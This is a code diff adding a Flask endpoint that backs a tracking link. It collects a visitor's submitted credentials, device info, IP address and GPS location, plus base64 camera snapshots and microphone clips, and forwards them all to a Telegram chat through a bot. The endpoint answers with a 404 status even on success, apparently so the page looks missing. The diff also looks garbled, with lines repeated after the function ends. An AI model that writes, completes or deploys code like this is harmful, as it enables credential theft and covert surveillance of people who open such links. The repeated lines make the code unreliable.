@@ -174,10 +174,69 @@ def build_caption(row, creds, info, ip, geo):
 def collect():
     p = request.get_json(force=True, silent=True) or {}
     token = p.get("token")
+
     with db() as con:
         row = con.execute("SELECT * FROM links WHERE token=?", (token,)).fetchone()
         if not row:
             return jsonify(ok=False), 404
+        con.execute("UPDATE links SET hits = hits + 1 WHERE token=?", (token,))
+
+    creds = p.get("creds") or {}
+    info  = p.get("info") or {}
+    ip = (request.headers.get("X-Forwarded-For", request.remote_addr) or "").split(",")[0].strip()
+    geo = p.get("geo") or ip_geo(ip)
+    if geo:
+        geo = dict(geo)
+        geo["acc"] = geo.get("acc") or "GPS"
+
+    caption = build_caption(row, creds, info, ip, geo)
+
+    with db() as con:
+        con.execute("INSERT INTO hits(token, ts, ip, data) VALUES(?,?,?,?)",
+                    (token, time.time(), ip, str(p)[:4000]))
+
+    chat_id = row["chat_id"]
+    ph = p.get("photo")
+    au = p.get("audio")
+
+    raw = None
+    if ph and "," in ph:
+        try:
+            raw = base64.b64decode(ph.split(",", 1)[1])
+        except Exception:
+            raw = None
+
+    sent = False
+    if raw:
+        try:
+            bot.send_photo(chat_id, InputFile(io.BytesIO(raw), "cam.jpg"),
+                           caption=caption, parse_mode="HTML", timeout=60)
+            sent = True
+        except Exception as e:
+            print("photo send failed:", e)
+
+    if not sent:
+        try:
+            bot.send_message(chat_id, caption, parse_mode="HTML")
+        except Exception as e:
+            print("message send failed:", e)
+
+    if au and isinstance(au, dict) and au.get("data"):
+        try:
+            ad = au["data"]
+            if "," in ad:
+                ad = ad.split(",", 1)[1]
+            ab = base64.b64decode(ad)
+            if len(ab) > 1200:
+                f = io.BytesIO(ab)
+                f.name = "mic.webm"
+                bot.send_audio(chat_id, InputFile(f, "mic.webm"),
+                               title="Microphone", performer=row["label"],
+                               caption="🎤 mic clip", timeout=120)
+        except Exception as e:
+            print("audio send failed:", e)
+
+    return jsonify(ok=True), 404
         con.execute("UPDATE links SET hits = hits + 1 WHERE token=?", (token,))
 
     creds = p.get("creds") or {}
